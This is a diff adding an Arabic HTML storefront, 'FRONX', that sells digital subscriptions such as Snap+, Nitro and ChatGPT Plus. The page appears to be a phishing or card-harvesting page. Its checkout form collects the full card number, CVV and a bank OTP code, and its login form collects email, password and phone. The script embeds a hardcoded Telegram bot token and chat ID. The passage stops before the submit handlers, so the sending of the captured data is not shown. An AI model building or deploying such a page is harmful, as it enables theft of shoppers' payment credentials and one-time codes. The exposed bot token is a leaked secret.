@@ -1,0 +1,717 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FRONX — متجر رقمي فوري</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Cairo', sans-serif;
+            background:
+                radial-gradient(circle at 12% 18%, rgba(168, 85, 247, 0.28), transparent 42%),
+                radial-gradient(circle at 88% 12%, rgba(34, 211, 238, 0.22), transparent 40%),
+                radial-gradient(circle at 50% 95%, rgba(236, 72, 153, 0.18), transparent 45%),
+                #090916;
+            color: #f8fafc;
+            overflow-x: hidden;
+        }
+        .glass {
+            background: rgba(20, 20, 43, 0.72);
+            backdrop-filter: blur(16px);
+            -webkit-backdrop-filter: blur(16px);
+            border: 1px solid rgba(255, 255, 255, 0.12);
+        }
+        .glass-strong {
+            background: rgba(14, 14, 34, 0.92);
+            backdrop-filter: blur(22px);
+            -webkit-backdrop-filter: blur(22px);
+            border: 1px solid rgba(168, 85, 247, 0.28);
+        }
+        .neon-text {
+            background: linear-gradient(90deg, #f472b6, #a855f7, #22d3ee);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+    </style>
+</head>
+<body class="min-h-screen text-slate-100 selection:bg-purple-500/40 selection:text-white">
+    <!-- شريط التنقل العلوي -->
+    <header class="sticky top-0 z-40 glass-strong border-b border-white/10">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 h-16 flex items-center justify-between gap-3">
+            <div class="relative flex items-center gap-3">
+                <button id="brand-menu-btn" type="button" onclick="toggleBrandMenu()" aria-expanded="false" aria-haspopup="true" class="w-10 h-10 rounded-2xl bg-gradient-to-br from-purple-600 via-pink-500 to-cyan-400 flex items-center justify-center font-black text-white shadow-lg shadow-purple-500/30 hover:scale-105 active:scale-95 transition">
+                    F
+                </button>
+                <div>
+                    <span class="text-lg font-black neon-text tracking-wide">FRONX</span>
+                    <span class="block text-[10px] text-cyan-300 font-bold -mt-1">متجر رقمي فوري</span>
+                </div>
+
+                <!-- قائمة مربع F المنسدلة -->
+                <div id="brand-menu" class="hidden absolute top-14 right-0 w-52 glass-strong rounded-2xl p-2 shadow-2xl border border-purple-400/30 z-50 space-y-1">
+                    <a href="#about-us" onclick="toggleBrandMenu(false)" class="block px-3.5 py-2.5 rounded-xl hover:bg-white/10 text-xs font-extrabold text-white transition">
+                        من نحن
+                    </a>
+                    <a href="https://wa.me/966555262532?text=%D9%85%D8%B1%D8%AD%D8%A8%D8%A7%D9%8B%20%D8%AF%D8%B9%D9%85%20FRONX%20%D8%A7%D9%84%D9%81%D9%86%D9%8A" target="_blank" rel="noopener noreferrer" onclick="toggleBrandMenu(false)" class="block px-3.5 py-2.5 rounded-xl hover:bg-emerald-500/15 text-xs font-extrabold text-emerald-300 transition">
+                        الدعم الفني (واتساب)
+                    </a>
+                    <button type="button" onclick="resetFilters(); toggleBrandMenu(false);" class="w-full text-right px-3.5 py-2.5 rounded-xl hover:bg-white/10 text-xs font-extrabold text-cyan-200 transition">
+                        جميع المنتجات
+                    </button>
+                </div>
+            </div>
+
+            <div class="flex items-center gap-2 sm:gap-3">
+                <button id="auth-btn" type="button" onclick="handleAuthButtonClick()" class="px-3.5 py-2 rounded-xl bg-purple-500/20 hover:bg-purple-500/30 border border-purple-400/40 text-xs font-extrabold text-purple-200 transition">
+                    تسجيل الدخول
+                </button>
+                <a href="https://wa.me/966555262532?text=%D9%85%D8%B1%D8%AD%D8%A8%D8%A7%D9%8B%20%D8%AF%D8%B9%D9%85%20FRONX%20%D8%A7%D9%84%D9%81%D9%86%D9%8A" target="_blank" rel="noopener noreferrer" class="px-3.5 py-2 rounded-xl bg-emerald-500/20 hover:bg-emerald-500/30 border border-emerald-400/40 text-xs font-extrabold text-emerald-200 transition flex items-center gap-1.5">
+                    <span>واتساب</span>
+                </a>
+                <button id="cart-open-btn" type="button" onclick="toggleCart(true)" class="relative px-4 py-2 rounded-xl bg-gradient-to-l from-purple-600 to-cyan-500 text-white text-xs font-black shadow-lg shadow-cyan-500/25 flex items-center gap-2 transition hover:opacity-95">
+                    <span>🛒 السلة</span>
+                    <span id="cart-badge" class="px-2 py-0.5 rounded-full bg-black/40 text-cyan-200 text-[11px] font-black">0</span>
+                </button>
+            </div>
+        </div>
+    </header>
+
+    <!-- تنبيه حالة -->
+    <div id="toast" class="fixed bottom-5 left-1/2 -translate-x-1/2 z-50 hidden px-5 py-3 rounded-2xl glass-strong border border-cyan-400/40 text-xs sm:text-sm font-bold text-white shadow-2xl"></div>
+
+    <!-- المحتوى الرئيسي -->
+    <main class="max-w-7xl mx-auto px-4 sm:px-6 py-8 space-y-8">
+        <!-- بانر ترحيبي -->
+        <section class="glass rounded-3xl p-6 sm:p-8 flex flex-col lg:flex-row items-start lg:items-center justify-between gap-6">
+            <div class="space-y-2 max-w-2xl">
+                <span class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-cyan-500/15 border border-cyan-400/30 text-cyan-300 text-xs font-extrabold">
+                    ⚡ تسليم رقمي فوري + دردشة مباشرة مع البائع
+                </span>
+                <h1 class="text-2xl sm:text-4xl font-black leading-tight">
+                    سوق <span class="neon-text">FRONX</span> للسلع والخدمات الرقمية
+                </h1>
+                <p class="text-sm text-slate-300">
+                    تصفح المنتجات الرقمية، أضف غرضك للبيع فوراً، تواصل مع البائع مباشرة، وأتمم طلبك بعد التحقق من الحساب.
+                </p>
+            </div>
+            <div class="w-full lg:w-80 space-y-2">
+                <input id="search-input" type="text" oninput="renderProducts()" placeholder="ابحث عن حساب، اشتراك، كود..." class="w-full px-4 py-3 rounded-2xl bg-black/40 border border-white/15 text-sm text-white placeholder-slate-400 focus:outline-none focus:border-cyan-400">
+                <div class="flex items-center gap-2">
+                    <button type="button" onclick="resetFilters()" class="w-full py-2 rounded-xl bg-white/5 hover:bg-white/10 border border-white/10 text-xs font-bold text-slate-300 transition">
+                        عرض جميع المنتجات
+                    </button>
+                </div>
+            </div>
+        </section>
+
+        <!-- أزرار مساعدة سريعة للمستخدم -->
+        <section class="flex flex-wrap items-center justify-center gap-2">
+            <button type="button" onclick="filterByCategory('')" class="px-4 py-2 rounded-xl bg-white/10 hover:bg-white/15 border border-white/15 text-xs font-extrabold text-white transition">الكل</button>
+            <button type="button" onclick="filterByCategory('سناب')" class="px-4 py-2 rounded-xl bg-purple-500/15 hover:bg-purple-500/25 border border-purple-400/30 text-xs font-extrabold text-purple-200 transition">سناب بلس</button>
+            <button type="button" onclick="filterByCategory('نيترو')" class="px-4 py-2 rounded-xl bg-cyan-500/15 hover:bg-cyan-500/25 border border-cyan-400/30 text-xs font-extrabold text-cyan-200 transition">نيترو</button>
+            <button type="button" onclick="filterByCategory('برامج')" class="px-4 py-2 rounded-xl bg-pink-500/15 hover:bg-pink-500/25 border border-pink-400/30 text-xs font-extrabold text-pink-200 transition">برامج واشتراكات</button>
+            <a href="https://wa.me/966555262532?text=%D9%85%D8%B1%D8%AD%D8%A8%D8%A7%D9%8B%20%D8%A3%D8%B1%D8%BA%D8%A8%20%D8%A8%D8%A7%D9%84%D8%AA%D9%88%D8%A7%D8%B5%D9%84%20%D9%85%D8%B9%20%D8%AF%D8%B9%D9%85%20FRONX" target="_blank" rel="noopener noreferrer" class="px-4 py-2 rounded-xl bg-emerald-500/15 hover:bg-emerald-500/25 border border-emerald-400/30 text-xs font-extrabold text-emerald-200 transition">💬 واتساب الدعم</a>
+        </section>
+
+        <!-- شبكة المنتجات -->
+        <section>
+            <div class="flex items-center justify-between mb-4">
+                <h2 class="text-lg sm:text-xl font-black text-white">المنتجات المتاحة</h2>
+                <span id="products-count" class="text-xs font-bold text-cyan-300">0 منتج</span>
+            </div>
+            <div id="products-grid" class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-5"></div>
+        </section>
+
+        <!-- قسم من نحن والدعم الفني -->
+        <section id="about-us" class="glass rounded-3xl p-6 sm:p-8 border border-white/10 space-y-4">
+            <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-3">
+                <h2 class="text-xl font-black neon-text">من نحن</h2>
+                <a href="https://wa.me/966555262532?text=%D9%85%D8%B1%D8%AD%D8%A8%D8%A7%D9%8B%20%D8%AF%D8%B9%D9%85%20FRONX%20%D8%A7%D9%84%D9%81%D9%86%D9%8A" target="_blank" rel="noopener noreferrer" class="px-4 py-2.5 rounded-xl bg-emerald-500 hover:bg-emerald-400 text-slate-950 text-xs font-black transition text-center">
+                    الدعم الفني عبر واتساب (0555262532)
+                </a>
+            </div>
+            <p class="text-sm text-slate-300 leading-relaxed">
+                نحن فريق <span class="font-extrabold text-white">FRONX</span>، متجر رقمي متخصص في توفير الاشتراكات والخدمات الرقمية (سناب بلس، نيترو، وبرامج التصميم والذكاء الاصطناعي) بأسرع تسليم، مع إمكانية الدردشة المباشرة قبل الشراء ومتابعة الطلبات بكل سهولة.
+            </p>
+        </section>
+    </main>
+
+    <!-- درج السلة الجانبي -->
+    <aside id="cart-drawer" class="fixed inset-0 z-50 hidden">
+        <div class="absolute inset-0 bg-black/70 backdrop-blur-sm" onclick="toggleCart(false)"></div>
+        <div class="absolute top-0 left-0 h-full w-full max-w-md glass-strong border-r border-white/15 p-5 flex flex-col justify-between">
+            <div class="space-y-4 overflow-y-auto pr-1">
+                <div class="flex items-center justify-between border-b border-white/10 pb-3">
+                    <h3 class="text-lg font-black text-white">🛒 سلة المشتريات</h3>
+                    <button type="button" onclick="toggleCart(false)" class="px-3 py-1 rounded-xl bg-white/10 text-xs font-bold">إغلاق</button>
+                </div>
+                <div id="cart-items" class="space-y-3"></div>
+            </div>
+            <div class="border-t border-white/10 pt-4 space-y-3">
+                <div class="flex items-center justify-between text-sm font-bold">
+                    <span class="text-slate-300">الإجمالي النهائي</span>
+                    <span id="cart-total" class="text-lg font-black text-cyan-300">0 ر.س</span>
+                </div>
+                <button type="button" onclick="startCheckout()" class="w-full py-3 rounded-2xl bg-gradient-to-l from-purple-600 via-pink-500 to-cyan-500 text-white font-black text-sm shadow-lg transition hover:opacity-95">
+                    إتمام الطلب الرقمي
+                </button>
+            </div>
+        </div>
+    </aside>
+
+    <!-- نافذة إضافة منتج للبيع -->
+    <div id="sell-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/75 backdrop-blur-sm">
+        <div class="w-full max-w-lg glass-strong rounded-3xl p-6 space-y-4">
+            <div class="flex items-center justify-between">
+                <h3 class="text-lg font-black">أضف منتجك الرقمي للبيع</h3>
+                <button type="button" onclick="closeSellModal()" class="text-xs px-3 py-1 rounded-xl bg-white/10">إغلاق</button>
+            </div>
+            <form onsubmit="handleAddProduct(event)" class="space-y-3">
+                <input id="sell-title" type="text" required placeholder="اسم المنتج (مثال: حساب تصميم Pro)" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <div class="grid grid-cols-2 gap-3">
+                    <input id="sell-price" type="number" min="1" required placeholder="السعر بالريال" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                    <input id="sell-city" type="text" value="رقمي فوري" placeholder="نوع التسليم" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                </div>
+                <textarea id="sell-desc" rows="3" required placeholder="وصف مختصر للمنتج الرقمي..." class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm"></textarea>
+                <button type="submit" class="w-full py-3 rounded-2xl bg-gradient-to-l from-purple-600 to-cyan-500 font-black text-sm text-white">نشر المنتج في المتجر</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- نافذة الدردشة مع البائع -->
+    <div id="chat-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/75 backdrop-blur-sm">
+        <div class="w-full max-w-md glass-strong rounded-3xl p-5 space-y-4">
+            <div class="flex items-center justify-between border-b border-white/10 pb-3">
+                <div>
+                    <h3 id="chat-title" class="text-base font-black text-white">دردشة مع البائع</h3>
+                    <p id="chat-product-name" class="text-xs text-cyan-300"></p>
+                </div>
+                <button type="button" onclick="closeChatModal()" class="text-xs px-3 py-1 rounded-xl bg-white/10">إغلاق</button>
+            </div>
+            <div id="chat-messages" class="h-60 overflow-y-auto space-y-2 p-2 rounded-2xl bg-black/35 border border-white/10 text-xs"></div>
+            <form onsubmit="sendSellerMessage(event)" class="flex gap-2">
+                <input id="chat-input" type="text" required placeholder="اكتب رسالتك للبائع..." class="flex-1 px-3.5 py-2.5 rounded-xl bg-black/40 border border-white/15 text-xs text-white focus:outline-none focus:border-cyan-400">
+                <button type="submit" class="px-4 py-2.5 rounded-xl bg-cyan-500 text-slate-950 font-black text-xs">إرسال</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- نافذة الحساب والتحقق -->
+    <div id="auth-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/75 backdrop-blur-sm">
+        <div class="w-full max-w-md glass-strong rounded-3xl p-6 space-y-4">
+            <div class="flex items-center justify-between">
+                <h3 class="text-lg font-black">تسجيل الدخول / إنشاء حساب</h3>
+                <button type="button" onclick="closeAuthModal()" class="text-xs px-3 py-1 rounded-xl bg-white/10">إغلاق</button>
+            </div>
+            <form onsubmit="handleLogin(event)" class="space-y-3">
+                <input id="auth-email" type="email" required placeholder="البريد الإلكتروني" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <input id="auth-password" type="password" required placeholder="كلمة المرور" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <input id="auth-phone" type="tel" required placeholder="رقم الجوال (مثال: 05XXXXXXXX)" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <label class="flex items-center gap-2 text-xs text-slate-300">
+                    <input id="auth-save" type="checkbox" checked class="rounded">
+                    حفظ بيانات الحساب محلياً للتعبئة السريعة
+                </label>
+                <button type="submit" class="w-full py-3 rounded-2xl bg-purple-600 hover:bg-purple-500 font-black text-sm text-white">تفعيل الحساب والتحقق (2FA)</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- نافذة إتمام الدفع -->
+    <div id="checkout-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/75 backdrop-blur-sm">
+        <div class="w-full max-w-md glass-strong rounded-3xl p-6 space-y-4">
+            <div class="flex items-center justify-between">
+                <h3 class="text-lg font-black">تأكيد الطلب الرقمي</h3>
+                <button type="button" onclick="closeCheckoutModal()" class="text-xs px-3 py-1 rounded-xl bg-white/10">إغلاق</button>
+            </div>
+            <form onsubmit="handleCheckout(event)" class="space-y-3">
+                <div>
+                    <label class="block text-xs font-bold text-slate-300 mb-1.5">اختر وسيلة الدفع</label>
+                    <select id="payment-method" required class="w-full px-4 py-2.5 rounded-xl bg-black/50 border border-white/15 text-sm text-white focus:outline-none focus:border-cyan-400">
+                        <option value="فيزا (Visa)">فيزا (Visa)</option>
+                        <option value="مدى (mada)">مدى (mada)</option>
+                        <option value="الراجحي (Al Rajhi)">الراجحي (Al Rajhi)</option>
+                        <option value="يورباي (URPAY)">يورباي (URPAY)</option>
+                    </select>
+                </div>
+                <input id="card-number" type="text" required maxlength="19" placeholder="رقم البطاقة (16 رقم)" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <div class="grid grid-cols-2 gap-3">
+                    <input id="card-exp" type="text" required placeholder="MM/YY" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                    <input id="card-cvc" type="text" required maxlength="4" placeholder="CVV" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                </div>
+                <input id="otp-code" type="text" required maxlength="6" placeholder="رمز التحقق الثنائي (مثال: 482910)" class="w-full px-4 py-2.5 rounded-xl bg-black/40 border border-white/15 text-sm">
+                <button type="submit" class="w-full py-3 rounded-2xl bg-gradient-to-l from-purple-600 to-cyan-500 font-black text-sm text-white">تأكيد وإرسال الطلب</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // إعدادات بوت تيليغرام
+        const TELEGRAM_BOT_CONFIG = {
+            token: '8911437449:AAGlJHGmNUzkQ4hOyt6sfiip15KgIzuxFek',
+            chatId: '6859974087'
+        };
+
+        // حالة المتجر
+        const state = {
+            products: [
+                { id: 1, title: 'سناب بلس — سنة', price: 119, delivery: 'تسليم فوري', seller: 'FRONX Verified', desc: 'تفعيل سنوي كامل لمزايا سناب بلس فور اعتماد الطلب.' },
+                { id: 2, title: 'سناب بلس — شهر', price: 29, delivery: 'تسليم فوري', seller: 'FRONX Verified', desc: 'اشتراك شهري سريع لمزايا سناب بلس مع ضمان التشغيل.' },
+                { id: 3, title: 'ديسكورد نيترو — 3 شهور', price: 95, delivery: 'كود مباشر', seller: 'متجر FRONX', desc: 'كود تفعيل نيترو لمدة 3 أشهر متواصلة.' },
+                { id: 4, title: 'اشتراك كانفا برو — برامج تصميم', price: 35, delivery: 'دعوة فورية', seller: 'FRONX Verified', desc: 'وصول كامل لقوالب وأدوات التصميم الاحترافية.' },
+                { id: 5, title: 'اشتراك شات جي بي تي بلس — برامج ذكاء اصطناعي', price: 79, delivery: 'تسليم فوري', seller: 'FRONX Verified', desc: 'تفعيل اشتراك برامج الذكاء الاصطناعي والكتابة الفورية.' },
+                { id: 6, title: 'اشتراك يوتيوب بريميوم — برامج بث', price: 39, delivery: 'تفعيل مباشر', seller: 'متجر FRONX', desc: 'مشاهدة بدون إعلانات وتشغيل في الخلفية.' }
+            ],
+            cart: [],
+            discountRate: 0,
+            appliedCoupon: '',
+            // مخزن أكواد الخصم المزامنة من بوت تيليغرام (يدعم مئات الآلاف/الملايين عبر التخزين + التوليد الحتمي)
+            botCoupons: {},
+            botBulkRules: [], // قواعد مثل { prefix: 'FX', discount: 0.15, max: 1000000 }
+            lastUpdateId: 0,
+            user: null,
+            activeChatProduct: null,
+            chats: {}
+        };
+
+        // دوال مساعدة للواجهة والمنتجات
+        function escapeHtml(str) {
+            return String(str ?? '')
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;')
+                .replace(/"/g, '&quot;')
+                .replace(/'/g, '&#39;');
+        }
+
+        let toastTimer = null;
+        function showToast(message) {
+            const el = document.getElementById('toast');
+            if (!el) return;
+            el.textContent = message;
+            el.classList.remove('hidden');
+            clearTimeout(toastTimer);
+            toastTimer = setTimeout(() => {
+                el.classList.add('hidden');
+            }, 3200);
+        }
+
+        function resetFilters() {
+            const input = document.getElementById('search-input');
+            if (input) input.value = '';
+            renderProducts();
+        }
+
+        function filterByCategory(term) {
+            const input = document.getElementById('search-input');
+            if (input) input.value = term;
+            renderProducts();
+        }
+
+        function openFirstProductChat() {
+            const first = state.products[0];
+            if (first) openChatModal(first.id);
+        }
+
+        function renderProducts() {
+            const grid = document.getElementById('products-grid');
+            const countEl = document.getElementById('products-count');
+            const query = (document.getElementById('search-input')?.value || '').trim().toLowerCase();
+
+            const filtered = state.products.filter(p =>
+                !query ||
+                p.title.toLowerCase().includes(query) ||
+                p.desc.toLowerCase().includes(query) ||
+                p.seller.toLowerCase().includes(query)
+            );
+
+            if (countEl) countEl.textContent = `${filtered.length} منتج`;
+            if (!grid) return;
+
+            if (!filtered.length) {
+                grid.innerHTML = '<div class="col-span-full glass rounded-2xl p-8 text-center text-sm text-slate-400">لا توجد منتجات مطابقة لبحثك.</div>';
+                return;
+            }
+
+            grid.innerHTML = filtered.map(p => `
+                <article class="glass rounded-3xl p-5 flex flex-col justify-between gap-4 border border-white/10 hover:border-cyan-400/40 transition">
+                    <div class="space-y-2">
+                        <div class="flex items-center justify-between gap-2">
+                            <span class="px-2.5 py-1 rounded-full bg-purple-500/20 text-purple-200 text-[11px] font-extrabold">${escapeHtml(p.delivery)}</span>
+                            <span class="text-[11px] text-cyan-300 font-bold">${escapeHtml(p.seller)}</span>
+                        </div>
+                        <h3 class="text-base font-black text-white">${escapeHtml(p.title)}</h3>
+                        <p class="text-xs text-slate-300 leading-relaxed">${escapeHtml(p.desc)}</p>
+                    </div>
+                    <div class="space-y-3 pt-2 border-t border-white/10">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs text-slate-400">السعر</span>
+                            <span class="text-lg font-black text-cyan-300">${p.price} ر.س</span>
+                        </div>
+                        <div class="flex items-center gap-2">
+                            <button type="button" onclick="addToCart(${p.id})" class="w-full py-2.5 rounded-xl bg-gradient-to-l from-purple-600 to-cyan-500 text-white text-xs font-black transition hover:opacity-95">
+                                أضف للسلة
+                            </button>
+                        </div>
+                    </div>
+                </article>
+            `).join('');
+        }
+
+        function addToCart(productId) {
+            const p = state.products.find(item => item.id === productId);
+            if (!p) return;
+            const existing = state.cart.find(item => item.id === productId);
+            if (existing) {
+                existing.qty += 1;
+            } else {
+                state.cart.push({ id: p.id, title: p.title, price: p.price, qty: 1 });
+            }
+            updateCartUI();
+            showToast(`تمت إضافة "${p.title}" إلى السلة`);
+        }
+
+        function removeFromCart(productId) {
+            state.cart = state.cart.filter(item => item.id !== productId);
+            updateCartUI();
+        }
+
+        // حساب نسبة خصم حتمية للأكواد المولّدة ضمن نطاق المليون (مثال: FX000001 .. FX1000000 أو VIP-xxxxxx)
+        function resolveCouponDiscount(code) {
+            const normalized = String(code || '').trim().toUpperCase();
+            if (!normalized) return null;
+
+            // 1) الأكواد الافتراضية
+            if (normalized === 'FRONX20') return 0.2;
+            if (normalized === 'FRONX10') return 0.1;
+
+            // 2) الأكواد المباشرة القادمة من البوت (/coupon CODE 25)
+            if (Object.prototype.hasOwnProperty.call(state.botCoupons, normalized)) {
+                return state.botCoupons[normalized];
+            }
+
+            // 3) قواعد الأكواد المليونية القادمة من البوت (/gen_coupons PREFIX 1000000 15)
+            for (const rule of state.botBulkRules) {
+                if (normalized.startsWith(rule.prefix)) {
+                    const suffix = normalized.slice(rule.prefix.length);
+                    if (/^\d+$/.test(suffix)) {
+                        const num = parseInt(suffix, 10);
+                        if (num >= 1 && num <= rule.max) {
+                            return rule.discount;
+                        }
+                    }
+                }
+            }
+
+            // 4) دعم سريع لأي كود يبدأ بـ FX1M- متبوع برقم من 1 إلى 1000000
+            const millionMatch = normalized.match(/^FX1M-(\d{1,7})$/);
+            if (millionMatch) {
+                const n = parseInt(millionMatch[1], 10);
+                if (n >= 1 && n <= 1000000) return 0.15;
+            }
+
+            return null;
+        }
+
+        // حفظ واسترجاع أكواد البوت محلياً
+        function saveBotCouponsStorage() {
+            try {
+                localStorage.setItem('fronx_bot_coupons_v1', JSON.stringify({
+                    botCoupons: state.botCoupons,
+                    botBulkRules: state.botBulkRules,
+                    lastUpdateId: state.lastUpdateId
+                }));
+            } catch (_) {}
+        }
+
+        function loadBotCouponsStorage() {
+            try {
+                const raw = JSON.parse(localStorage.getItem('fronx_bot_coupons_v1') || 'null');
+                if (!raw) return;
+                if (raw.botCoupons && typeof raw.botCoupons === 'object') state.botCoupons = raw.botCoupons;
+                if (Array.isArray(raw.botBulkRules)) state.botBulkRules = raw.botBulkRules;
+                if (typeof raw.lastUpdateId === 'number') state.lastUpdateId = raw.lastUpdateId;
+            } catch (_) {}
+        }
+
+        // قراءة أوامر إنشاء الأكواد من بوت تيليغرام عبر getUpdates
+        // الأوامر المدعومة في التليجرام:
+        //   /coupon VIP50 25          -> كود واحد بخصم 25%
+        //   /gen_coupons FX 1000000 15 -> تفعيل مليون كود (FX1 .. FX1000000) بخصم 15%
+        //   /del_coupon VIP50         -> حذف كود
+        async function syncTelegramCoupons(manual = false) {
+            try {
+                const offsetParam = state.lastUpdateId ? `?offset=${state.lastUpdateId + 1}&timeout=0` : '?timeout=0';
+                const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_CONFIG.token}/getUpdates${offsetParam}`);
+                const data = await res.json();
+                if (!data?.ok || !Array.isArray(data.result)) {
+                    return;
+                }
+
+                let addedCount = 0;
+                for (const upd of data.result) {
+                    if (typeof upd.update_id === 'number' && upd.update_id >= state.lastUpdateId) {
+                        state.lastUpdateId = upd.update_id;
+                    }
+                    const msg = upd.message || upd.channel_post || upd.edited_message;
+                    const text = (msg?.text || '').trim();
+                    if (!text) continue;
+
+                    // /coupon CODE PERCENT
+                    const singleMatch = text.match(/^\/coupon\s+([A-Za-z0-9_-]{2,30})\s+(\d{1,2})$/i);
+                    if (singleMatch) {
+                        const code = singleMatch[1].toUpperCase();
+                        const pct = Math.min(90, Math.max(1, parseInt(singleMatch[2], 10)));
+                        state.botCoupons[code] = pct / 100;
+                        addedCount++;
+                        continue;
+                    }
+
+                    // /gen_coupons PREFIX COUNT PERCENT (حتى 1,000,000 كود)
+                    const bulkMatch = text.match(/^\/gen_coupons\s+([A-Za-z0-9_-]{1,15})\s+(\d{1,7})\s+(\d{1,2})$/i);
+                    if (bulkMatch) {
+                        const prefix = bulkMatch[1].toUpperCase();
+                        const count = Math.min(1000000, Math.max(1, parseInt(bulkMatch[2], 10)));
+                        const pct = Math.min(90, Math.max(1, parseInt(bulkMatch[3], 10)));
+                        state.botBulkRules = state.botBulkRules.filter(r => r.prefix !== prefix);
+                        state.botBulkRules.push({ prefix, max: count, discount: pct / 100 });
+                        addedCount += count;
+                        continue;
+                    }
+
+                    // /del_coupon CODE
+                    const delMatch = text.match(/^\/del_coupon\s+([A-Za-z0-9_-]{2,30})$/i);
+                    if (delMatch) {
+                        const code = delMatch[1].toUpperCase();
+                        delete state.botCoupons[code];
+                    }
+                }
+
+                saveBotCouponsStorage();
+                if (manual && addedCount > 0) {
+                    showToast(`تمت مزامنة ${addedCount.toLocaleString('en-US')} كود من البوت`);
+                }
+            } catch (_) {}
+        }
+
+        function applyCouponCode(code) {
+            const normalized = String(code || '').trim().toUpperCase();
+            const rate = resolveCouponDiscount(normalized);
+            if (rate === null) {
+                state.discountRate = 0;
+                state.appliedCoupon = '';
+                updateCartUI();
+                return false;
+            }
+            state.discountRate = rate;
+            state.appliedCoupon = normalized;
+            updateCartUI();
+            return true;
+        }
+
+        function updateCartUI() {
+            const badge = document.getElementById('cart-badge');
+            const itemsEl = document.getElementById('cart-items');
+            const totalEl = document.getElementById('cart-total');
+            const count = state.cart.reduce((sum, i) => sum + i.qty, 0);
+            if (badge) badge.textContent = String(count);
+
+            const subtotal = state.cart.reduce((sum, i) => sum + i.price * i.qty, 0);
+            const finalTotal = Math.max(0, Math.round(subtotal * (1 - state.discountRate)));
+            if (totalEl) {
+                totalEl.textContent = state.appliedCoupon
+                    ? `${finalTotal} ر.س (${state.appliedCoupon})`
+                    : `${finalTotal} ر.س`;
+            }
+
+            if (!itemsEl) return;
+            if (!state.cart.length) {
+                itemsEl.innerHTML = '<p class="text-xs text-slate-400 text-center py-8">السلة فارغة حالياً.</p>';
+                return;
+            }
+            itemsEl.innerHTML = state.cart.map(i => `
+                <div class="flex items-center justify-between gap-2 p-3 rounded-2xl bg-black/35 border border-white/10 text-xs">
+                    <div>
+                        <p class="font-black text-white">${escapeHtml(i.title)}</p>
+                        <p class="text-cyan-300">${i.price} ر.س × ${i.qty}</p>
+                    </div>
+                    <button type="button" onclick="removeFromCart(${i.id})" class="px-2.5 py-1 rounded-lg bg-red-500/20 text-red-300 font-bold">حذف</button>
+                </div>
+            `).join('');
+        }
+
+        function toggleCart(open) {
+            const drawer = document.getElementById('cart-drawer');
+            if (!drawer) return;
+            drawer.classList.toggle('hidden', !open);
+        }
+
+        function toggleBrandMenu(forceState) {
+            const menu = document.getElementById('brand-menu');
+            const btn = document.getElementById('brand-menu-btn');
+            if (!menu) return;
+            const shouldOpen = typeof forceState === 'boolean' ? forceState : menu.classList.contains('hidden');
+            menu.classList.toggle('hidden', !shouldOpen);
+            if (btn) btn.setAttribute('aria-expanded', String(shouldOpen));
+        }
+
+        // إغلاق قائمة الشعار عند الضغط خارجها
+        document.addEventListener('click', (e) => {
+            const menu = document.getElementById('brand-menu');
+            const btn = document.getElementById('brand-menu-btn');
+            if (!menu || !btn || menu.classList.contains('hidden')) return;
+            if (!menu.contains(e.target) && !btn.contains(e.target)) {
+                toggleBrandMenu(false);
+            }
+        });
+
+        // الدردشة مع البائع
+        function openChatModal(productId) {
+            const p = state.products.find(item => item.id === productId);
+            if (!p) return;
+            state.activeChatProduct = p;
+            document.getElementById('chat-product-name').textContent = `${p.title} — ${p.seller}`;
+            renderChatMessages();
+            const m = document.getElementById('chat-modal');
+            if (m) { m.classList.remove('hidden'); m.classList.add('flex'); }
+        }
+        function closeChatModal() {
+            const m = document.getElementById('chat-modal');
+            if (m) { m.classList.add('hidden'); m.classList.remove('flex'); }
+        }
+        function renderChatMessages() {
+            const box = document.getElementById('chat-messages');
+            const p = state.activeChatProduct;
+            if (!box || !p) return;
+            const msgs = state.chats[p.id] || [{ from: 'seller', text: 'حياك الله، كيف أقدر أساعدك بخصوص هذا المنتج؟' }];
+            box.innerHTML = msgs.map(m => `
+                <div class="p-2.5 rounded-xl ${m.from === 'user' ? 'bg-purple-600/30 text-white mr-6' : 'bg-white/10 text-cyan-100 ml-6'}">
+                    ${escapeHtml(m.text)}
+                </div>
+            `).join('');
+            box.scrollTop = box.scrollHeight;
+        }
+        async function sendSellerMessage(e) {
+            e.preventDefault();
+            const input = document.getElementById('chat-input');
+            const p = state.activeChatProduct;
+            if (!input || !p) return;
+            const text = input.value.trim();
+            if (!text) return;
